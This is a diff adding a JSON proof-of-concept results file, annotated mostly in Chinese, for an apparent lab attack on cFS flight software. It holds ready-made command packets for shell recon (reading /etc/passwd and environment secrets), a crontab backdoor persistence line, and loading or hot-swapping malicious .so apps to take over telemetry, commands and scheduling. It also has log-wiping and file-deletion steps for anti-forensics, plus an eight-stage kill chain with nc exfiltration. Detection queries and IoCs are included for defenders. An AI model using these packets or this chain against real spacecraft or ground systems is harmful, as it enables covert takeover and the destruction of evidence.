@@ -1,0 +1,471 @@
+{
+  "poc_id": "POC-28",
+  "finding_id": "CS-13",
+  "timestamp": "2026-04-28T06:23:46.723548+00:00",
+  "target": "127.0.0.1:1234",
+  "mode": {
+    "dry_run": false,
+    "aggressive": false,
+    "exec_shell": false,
+    "exec_start_app": false,
+    "exec_reload_app": false
+  },
+  "phase_a": {
+    "packets": {
+      "query_all_apps": "1806c000004109b12f63662f65735f6170705f71756572792e6461740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+      "cc10_clear_syslog_confirmed": "1806c00100010af5",
+      "query_all_tasks": "SKIPPED: CC unknown in Draco rc5",
+      "write_syslog": "1806c00200410df52f63662f65735f7379736c6f672e7478740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000"
+    },
+    "app_status": {
+      "CI_LAB": {
+        "evs_delta": 0,
+        "likely_running": false,
+        "pkt_hex": "1806c003001508ed43495f4c41420000000000000000000000000000"
+      },
+      "TO_LAB": {
+        "evs_delta": 0,
+        "likely_running": false,
+        "pkt_hex": "1806c004001508fc544f5f4c41420000000000000000000000000000"
+      },
+      "SCH_LAB": {
+        "evs_delta": 0,
+        "likely_running": false,
+        "pkt_hex": "1806c005001508bf5343485f4c414200000000000000000000000000"
+      },
+      "SAMPLE_APP": {
+        "evs_delta": 0,
+        "likely_running": false,
+        "pkt_hex": "1806c006001508ef53414d504c455f41505000000000000000000000"
+      },
+      "MM": {
+        "evs_delta": 0,
+        "likely_running": false,
+        "pkt_hex": "1806c007001508f74d4d000000000000000000000000000000000000"
+      },
+      "FM": {
+        "evs_delta": 0,
+        "likely_running": false,
+        "pkt_hex": "1806c008001508fc464d000000000000000000000000000000000000"
+      },
+      "SC": {
+        "evs_delta": 0,
+        "likely_running": false,
+        "pkt_hex": "1806c009001508e75343000000000000000000000000000000000000"
+      },
+      "HS": {
+        "evs_delta": 0,
+        "likely_running": false,
+        "pkt_hex": "1806c00a001508ec4853000000000000000000000000000000000000"
+      },
+      "CS": {
+        "evs_delta": 0,
+        "likely_running": false,
+        "pkt_hex": "1806c00b001508e74353000000000000000000000000000000000000"
+      },
+      "MD": {
+        "evs_delta": 0,
+        "likely_running": false,
+        "pkt_hex": "1806c00c001508fe4d44000000000000000000000000000000000000"
+      },
+      "LC": {
+        "evs_delta": 0,
+        "likely_running": false,
+        "pkt_hex": "1806c00d001508f84c43000000000000000000000000000000000000"
+      }
+    },
+    "running_apps": [],
+    "not_found_apps": [
+      "CI_LAB",
+      "TO_LAB",
+      "SCH_LAB",
+      "SAMPLE_APP",
+      "MM",
+      "FM",
+      "SC",
+      "HS",
+      "CS",
+      "MD",
+      "LC"
+    ],
+    "app_names_from_file": [],
+    "query_files": {
+      "apps": "/cf/es_app_query.dat",
+      "tasks": "/cf/es_task_query.dat",
+      "syslog": "/cf/es_syslog.txt"
+    },
+    "evs_delta": 0,
+    "draco_findings": {
+      "confirmed_user_apps": [],
+      "confirmed_absent": [
+        "CI_LAB",
+        "TO_LAB",
+        "SCH_LAB",
+        "SAMPLE_APP",
+        "MM",
+        "FM",
+        "SC",
+        "HS",
+        "CS",
+        "MD",
+        "LC"
+      ],
+      "total_app_entries_from_query": null,
+      "query_all_apps_evs_msg": null
+    },
+    "es_query_all_tasks_bug": "CC=10 in Draco rc5 expects 8-byte packet (no payload). Sending 72-byte packet causes EVS EID 23: Invalid msg length Expected=8. Fix: send empty payload for CC=10."
+  },
+  "phase_b": {
+    "es_shell_enabled": null,
+    "probe_pkt": "1806c00e00811af76563686f20706f6332385f70726f62650000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f63662f65735f70726f62652e747874000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+    "shell_commands": [
+      {
+        "command": "id",
+        "output_file": "/cf/es_sh_id.txt",
+        "description": "身份確認",
+        "pkt_hex": "1806c00f00811abb696400000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f63662f65735f73685f69642e747874000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 136,
+        "sent": false,
+        "output_content": null,
+        "shell_enabled": null
+      },
+      {
+        "command": "uname -a",
+        "output_file": "/cf/es_sh_uname.txt",
+        "description": "OS 版本資訊",
+        "pkt_hex": "1806c01000811ad7756e616d65202d6100000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f63662f65735f73685f756e616d652e747874000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 136,
+        "sent": false,
+        "output_content": null,
+        "shell_enabled": null
+      },
+      {
+        "command": "ps aux",
+        "output_file": "/cf/es_sh_ps.txt",
+        "description": "所有程序列表",
+        "pkt_hex": "1806c01100811af7707320617578000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f63662f65735f73685f70732e747874000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 136,
+        "sent": false,
+        "output_content": null,
+        "shell_enabled": null
+      },
+      {
+        "command": "cat /proc/version",
+        "output_file": "/cf/es_sh_ver.txt",
+        "description": "核心版本",
+        "pkt_hex": "1806c01200811af8636174202f70726f632f76657273696f6e00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f63662f65735f73685f7665722e7478740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 136,
+        "sent": false,
+        "output_content": null,
+        "shell_enabled": null
+      },
+      {
+        "command": "ls -la /cf/",
+        "output_file": "/cf/es_sh_ls.txt",
+        "description": "/cf/ 目錄列表",
+        "pkt_hex": "1806c01300811a9e6c73202d6c61202f63662f00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f63662f65735f73685f6c732e747874000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 136,
+        "sent": false,
+        "output_content": null,
+        "shell_enabled": null
+      },
+      {
+        "command": "cat /etc/passwd",
+        "output_file": "/cf/es_sh_passwd.txt",
+        "description": "使用者帳號（T-003）",
+        "pkt_hex": "1806c01400811a9f636174202f6574632f706173737764000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f63662f65735f73685f7061737377642e7478740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 136,
+        "sent": false,
+        "output_content": null,
+        "shell_enabled": null
+      },
+      {
+        "command": "env",
+        "output_file": "/cf/es_sh_env.txt",
+        "description": "環境變數（可能含金鑰）",
+        "pkt_hex": "1806c01500811abb656e76000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f63662f65735f73685f656e762e7478740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 136,
+        "sent": false,
+        "output_content": null,
+        "shell_enabled": null
+      },
+      {
+        "command": "find /cf -name '*.so'",
+        "output_file": "/cf/es_sh_so.txt",
+        "description": "已有 .so 檔案列表",
+        "pkt_hex": "1806c01600811a9a66696e64202f6366202d6e616d6520272a2e736f27000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f63662f65735f73685f736f2e747874000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 136,
+        "sent": false,
+        "output_content": null,
+        "shell_enabled": null
+      },
+      {
+        "command": "(crontab -l 2>/dev/null; echo '@reboot /cf/bd.sh') | crontab -",
+        "output_file": "/cf/es_sh_cron.txt",
+        "description": "Crontab 持久化植入",
+        "pkt_hex": "1806c01700811a972863726f6e746162202d6c20323e2f6465762f6e756c6c3b206563686f2027407265626f6f74202f63662f62642e73682729207c2063726f6e746162202d00002f63662f65735f73685f63726f6e2e74787400000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 136,
+        "sent": false,
+        "output_content": null,
+        "shell_enabled": null
+      },
+      {
+        "command": "rm -f /cf/es_sh_id.txt /cf/es_sh_ps.txt",
+        "output_file": "/cf/es_sh_clean.txt",
+        "description": "清除輸出檔（反取證）",
+        "pkt_hex": "1806c01800811aa4726d202d66202f63662f65735f73685f69642e747874202f63662f65735f73685f70732e747874000000000000000000000000000000000000000000000000002f63662f65735f73685f636c65616e2e747874000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 136,
+        "sent": false,
+        "output_content": null,
+        "shell_enabled": null
+      }
+    ],
+    "draco_rc5_finding": "Draco rc5 實測：ES_SHELL CC=26 已停用。EVS EID 22 ('Invalid ground command code') 確認此 CC 在此 build 無效。推測原因：Draco cmake 編譯選項 OMIT_DEPRECATED=TRUE 或 CFE_PLATFORM_ES_ENABLE_APP_REGISTRATION_SHELL 未設定。",
+    "detection_value": "攻擊者每次嘗試 ES_SHELL 均產生 EVS EID 22。9 次連續 EID 22 for CC=26 是強力 IoC → 新增 hunt 規則 CFS-ES-SHELL-PROBE。",
+    "fallback_rce_path": "ES_START_APP（需先上傳 .so，見 Phase D）"
+  },
+  "phase_c": {
+    "source_files": [
+      "bd_simple.c",
+      "bd_persistent.c",
+      "fake_to_lab.c"
+    ],
+    "source_dir": "poc_results/bd_source",
+    "build_script": "poc_results/bd_source/build_backdoors.sh",
+    "gcc_available": false,
+    "gcc_check_pkt": "1806c01900811ada776869636820676363203e202f63662f6763635f636865636b2e74787420323e26310000000000000000000000000000000000000000000000000000000000002f63662f6763635f636865636b2e7478740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+    "upload_vectors": {
+      "A": "docker cp + gcc in container",
+      "B": "POC-30 CFDP upload",
+      "C": "ES_SHELL compile-in-place (requires gcc)"
+    }
+  },
+  "phase_d": {
+    "scenarios": [
+      {
+        "app_file": "/cf/bd_simple.so",
+        "entry_point": "BD_SimpleMain",
+        "app_name": "BD_SIMPLE",
+        "priority": 200,
+        "stack_size": 16384,
+        "description": "單次執行後退出的簡單後門",
+        "pkt_hex": "1806c01a007904192f63662f62645f73696d706c652e736f00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000042445f53696d706c654d61696e0000000000000042445f53494d504c450000000000000000000000004000000000000001000000c8000000",
+        "pkt_len": 128,
+        "sent": false
+      },
+      {
+        "app_file": "/cf/bd_persistent.so",
+        "entry_point": "BD_PersistMain",
+        "app_name": "BD_PERSIST",
+        "priority": 180,
+        "stack_size": 32768,
+        "description": "持久 SB 監聽後門（讀取 CDS 啟動 flag）",
+        "pkt_hex": "1806c01b0079048f2f63662f62645f70657273697374656e742e736f000000000000000000000000000000000000000000000000000000000000000000000000000000000000000042445f506572736973744d61696e00000000000042445f5045525349535400000000000000000000008000000000000000000000b4000000",
+        "pkt_len": 128,
+        "sent": false
+      },
+      {
+        "app_file": "/cf/bd_simple.so",
+        "entry_point": "BD_SimpleMain",
+        "app_name": "SAMPLE_APP2",
+        "priority": 200,
+        "stack_size": 16384,
+        "description": "偽裝為 SAMPLE_APP2 以混淆 App 列表",
+        "pkt_hex": "1806c01c007904642f63662f62645f73696d706c652e736f00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000042445f53696d706c654d61696e0000000000000053414d504c455f41505032000000000000000000004000000000000001000000c8000000",
+        "pkt_len": 128,
+        "sent": false
+      }
+    ],
+    "pre_condition": ".so 檔案須透過 CFDP/FM/ES_SHELL+gcc 預先部署"
+  },
+  "phase_e": {
+    "reload_scenarios": [
+      {
+        "app_name": "TO_LAB",
+        "malicious_file": "/cf/fake_to_lab.so",
+        "description": "替換 TO_LAB → 攻擊者控制所有下行遙測",
+        "impact": "★★★★★ — 可注入假資料 / 隱藏攻擊跡象",
+        "attack_pkt": "1806c01d005507b9544f5f4c414200000000000000000000000000002f63662f66616b655f746f5f6c61622e736f00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "restore_pkt": "1806c01e005507ef544f5f4c414200000000000000000000000000002f63662f746f5f6c61622e736f000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 92
+      },
+      {
+        "app_name": "CI_LAB",
+        "malicious_file": "/cf/fake_ci_lab.so",
+        "description": "替換 CI_LAB → 攔截/丟棄上行指令",
+        "impact": "★★★★★ — 地面指令可能被截斷",
+        "attack_pkt": "1806c01f005507b943495f4c414200000000000000000000000000002f63662f66616b655f63695f6c61622e736f00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "restore_pkt": "1806c020005507ef43495f4c414200000000000000000000000000002f63662f63695f6c61622e736f000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 92
+      },
+      {
+        "app_name": "SCH_LAB",
+        "malicious_file": "/cf/fake_sch_lab.so",
+        "description": "替換 SCH_LAB → 控制整個 cFS 任務排程",
+        "impact": "★★★★★ — 可停止任何 App 的週期性執行",
+        "attack_pkt": "1806c021005507995343485f4c4142000000000000000000000000002f63662f66616b655f7363685f6c61622e736f000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "restore_pkt": "1806c022005507cf5343485f4c4142000000000000000000000000002f63662f7363685f6c61622e736f0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 92
+      },
+      {
+        "app_name": "SAMPLE_APP",
+        "malicious_file": "/cf/bd_persistent.so",
+        "description": "替換 SAMPLE_APP → 最低衝擊初始立足點",
+        "impact": "★★★ — SAMPLE_APP 功能喪失，影響較小",
+        "attack_pkt": "1806c0230055078b53414d504c455f415050000000000000000000002f63662f62645f70657273697374656e742e736f0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "restore_pkt": "1806c024005507ef53414d504c455f415050000000000000000000002f63662f73616d706c655f6170702e736f0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "pkt_len": 92
+      }
+    ],
+    "detection_gap": "ES_RELOAD_APP 使用相同 App 名稱 → App 列表無新增條目；唯一可靠偵測：.so 檔案 SHA256 hash 比對 baseline"
+  },
+  "phase_f": {
+    "cleanup_steps": [
+      {
+        "step": "ES_STOP_APP BD_SIMPLE",
+        "pkt_hex": "1806c025001505ad42445f53494d504c450000000000000000000000",
+        "description": "停止惡意 App BD_SIMPLE"
+      },
+      {
+        "step": "ES_STOP_APP BD_PERSIST",
+        "pkt_hex": "1806c026001505f942445f5045525349535400000000000000000000",
+        "description": "停止惡意 App BD_PERSIST"
+      },
+      {
+        "step": "ES_STOP_APP SAMPLE_APP2",
+        "pkt_hex": "1806c027001505d053414d504c455f41505032000000000000000000",
+        "description": "停止惡意 App SAMPLE_APP2"
+      },
+      {
+        "step": "FM_DELETE /cf/bd_simple.so",
+        "pkt_hex": "1882c02800410c932f63662f62645f73696d706c652e736f000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "description": "刪除 /cf/bd_simple.so"
+      },
+      {
+        "step": "FM_DELETE /cf/bd_persistent.so",
+        "pkt_hex": "1882c02900410c982f63662f62645f70657273697374656e742e736f0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "description": "刪除 /cf/bd_persistent.so"
+      },
+      {
+        "step": "FM_DELETE /cf/fake_to_lab.so",
+        "pkt_hex": "1882c02a00410cb92f63662f66616b655f746f5f6c61622e736f00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "description": "刪除 /cf/fake_to_lab.so"
+      },
+      {
+        "step": "FM_DELETE /cf/bd_out.txt",
+        "pkt_hex": "1882c02b00410c972f63662f62645f6f75742e7478740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "description": "刪除 /cf/bd_out.txt"
+      },
+      {
+        "step": "FM_DELETE /cf/es_sh_id.txt",
+        "pkt_hex": "1882c02c00410ca02f63662f65735f73685f69642e747874000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "description": "刪除 /cf/es_sh_id.txt"
+      },
+      {
+        "step": "FM_DELETE /cf/es_sh_ps.txt",
+        "pkt_hex": "1882c02d00410cae2f63662f65735f73685f70732e747874000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "description": "刪除 /cf/es_sh_ps.txt"
+      },
+      {
+        "step": "FM_DELETE /cf/es_sh_passwd.txt",
+        "pkt_hex": "1882c02e00410caf2f63662f65735f73685f7061737377642e7478740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "description": "刪除 /cf/es_sh_passwd.txt"
+      },
+      {
+        "step": "FM_DELETE /cf/gcc_check.txt",
+        "pkt_hex": "1882c02f00410cfe2f63662f6763635f636865636b2e7478740000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000",
+        "description": "刪除 /cf/gcc_check.txt"
+      },
+      {
+        "step": "ES_CLEAR_SYSLOG (CC=10)",
+        "pkt_hex": "1806c03000010af5",
+        "description": "★ 清除 ES Syslog（Draco rc5 CC=10 empty，EID 17，不可逆）",
+        "draco_confirmed": true
+      },
+      {
+        "step": "ES_CLEAR_ERLOG (CC=15)",
+        "pkt_hex": "1806c03100010ff0",
+        "description": "清除 ES 錯誤 log（CC=15，Draco rc5 未驗證）",
+        "draco_confirmed": false
+      }
+    ],
+    "total_steps": 13,
+    "residual_evidence": "即使執行完整 cleanup，以下證據仍可能殘留：\n  1. CCSDS pcap 中的 ES_START_APP / ES_STOP_APP 封包\n  2. filesystem inode 時間戳（若備份在 baseline 中）\n  3. 其他 App 的 EVS log 中若記錄了與後門 App 的 SB 互動\n  4. /proc/pid 在 App 執行期間的 state（若有 monitoring）"
+  },
+  "phase_g": {
+    "kill_chain": {
+      "T0_setup": {
+        "action": "POC-25 EVS Silent Mode",
+        "detail": "屏蔽 CI_LAB/TO_LAB/CFE_ES/CFE_FM 全部 EVS 事件",
+        "effect": "後續所有操作的 EVS IoC 全被屏蔽"
+      },
+      "T1_recon": {
+        "action": "POC-26 MM LOOKUP_SYM + PEEK",
+        "detail": "取得 cFS 記憶體佈局，讀取現有設定",
+        "effect": "掌握 App table slots、符號位址、CDS layout"
+      },
+      "T2_shell": {
+        "action": "POC-28 ES_SHELL",
+        "detail": "id; uname -a; ps aux; cat /etc/passwd → /cf/",
+        "effect": "OS 層級偵察；確認 gcc 可用性"
+      },
+      "T3_compile": {
+        "action": "POC-28 ES_SHELL + gcc",
+        "detail": "cd /cf && gcc -shared -fPIC bd_simple.c -o bd_simple.so",
+        "effect": "在衛星上直接編譯後門（不需 CFDP）"
+      },
+      "T4_rce": {
+        "action": "POC-28 ES_START_APP",
+        "detail": "/cf/bd_simple.so → BD_SimpleMain → system() → RCE",
+        "effect": "完整 OS 程式碼執行"
+      },
+      "T5_persist": {
+        "action": "POC-27 CDS Implant + POC-28 ES_RELOAD_APP",
+        "detail": "CDS 寫入觸發 flag + 載入持久後門 App",
+        "effect": "ProcessorReset 後自動重新執行 → 持久化"
+      },
+      "T6_exfil": {
+        "action": "POC-26 DUMP_IN_EVENT 或 ES_SHELL + nc",
+        "detail": "透過 EVS covert channel 或 nc 傳輸資料",
+        "effect": "任意 RAM / 檔案內容外洩"
+      },
+      "T7_cover": {
+        "action": "POC-28 ES_STOP_APP + FM_DELETE + POC-25 CLEAR_LOG",
+        "detail": "停止後門 + 刪除 .so + 抹除 EVS log",
+        "effect": "幾乎完全清除執行痕跡"
+      }
+    },
+    "packet_estimate": {
+      "poc25_evs_silence": "~12 封包 (5 App × DISABLE + 5 ADD_EVENT_FILTER + 2)",
+      "poc26_peek_recon": "~8 封包 (LOOKUP_SYM × 4 + PEEK × 4)",
+      "poc28_shell_recon": "~7 封包 (ES_SHELL × 7)",
+      "poc28_shell_compile": "1 封包 (ES_SHELL gcc)",
+      "poc28_start_app": "1 封包 (ES_START_APP)",
+      "poc27_cds_implant": "~3 封包 (POKE × 3)",
+      "poc28_reload_app": "1 封包 (ES_RELOAD_APP)",
+      "poc28_cleanup": "~15 封包 (STOP × 3 + DELETE × 8 + CLEAR × 2 + 2)",
+      "TOTAL": "~48 CCSDS 封包"
+    },
+    "stealth_rating": "★★★★★ (配合 POC-25 完全隱形)",
+    "complexity": "中等 — 所有步驟均可自動化為單一腳本"
+  },
+  "iocs": {
+    "evs_eids": {
+      "ES_START_INF_EID": "ES_START_APP 觸發 — 載入新 App",
+      "ES_STOP_INF_EID": "ES_STOP_APP 觸發",
+      "ES_RELOAD_INF_EID": "ES_RELOAD_APP 觸發 — 高危",
+      "ES_SHELL_INF_EID": "ES_SHELL 執行 — 極高危",
+      "ES_SHELL_ERR_EID": "ES_SHELL 執行失敗（若停用則觸發）",
+      "ES_APP_LOAD_ERR_EID": "ES_START_APP 載入失敗（.so 不存在）"
+    },
+    "hunt_queries": [
+      "docker exec <cfs> strings /ram/cfe_evs.log | grep -iE 'app loaded|start app|reload app'",
+      "docker exec <cfs> strings /ram/cfe_evs.log | grep -iE 'shell cmd|shellcmd|es shell'",
+      "docker exec <cfs> find /cf -name '*.so' -newer /cf/BASELINE_TIMESTAMP",
+      "diff <(strings /cf/es_app_query.dat) <(cat baseline/es_app_query.dat)",
+      "tshark -r capture.pcap -Y 'udp.dstport==1234 && data[0:2]==18:06' -T fields -e data"
+    ],
+    "bypass_with_poc25": "POC-25 DISABLE_APP_EVENT_TYPE CFE_ES 後：所有 ES EID 均被屏蔽 → hunt_cfs_attacks.py 無法偵測",
+    "remaining_detection": "唯二無法繞過的偵測：\n  1. CCSDS pcap APID=0x006 過濾（ES_CMD_MID=0x1806）\n  2. /cf/ 目錄 inode/mtime 基線比對（需 pre-attack snapshot）"
+  }
+}
